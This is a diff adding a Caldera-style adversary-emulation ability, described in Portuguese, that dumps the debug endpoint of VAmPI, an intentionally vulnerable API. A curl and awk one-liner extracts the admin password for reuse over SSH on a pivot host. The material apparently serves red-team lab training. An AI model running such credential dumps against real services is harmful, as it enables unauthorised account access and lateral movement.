@@ -1,0 +1,18 @@
+- id: c8a1f0d2-3b47-4e95-a6c1-9d2e7f4b8a30
+  name: BSDCorp - Dump de credenciais da VAmPI
+  description: >
+    Excessive Data Exposure na VAmPI. Popula (createdb, cenario) e dumpa /users/v1/_debug,
+    extraindo a senha do admin como bsdcorp.cred.password (=pass1), reusada no SSH. Validado no
+    pivo.
+  tactic: reconnaissance
+  technique:
+    attack_id: T1589
+    name: Gather Victim Identity Information
+  platforms:
+    linux:
+      sh:
+        command: |
+          curl -s http://vampi:5000/createdb >/dev/null 2>&1; curl -s http://vampi:5000/users/v1/_debug | awk -F'"' '/"admin": true/{f=1} f&&/"password":/{print $4; f=0}' | sort -u
+        parsers:
+          plugins.stockpile.app.parsers.basic:
+            - source: bsdcorp.cred.password
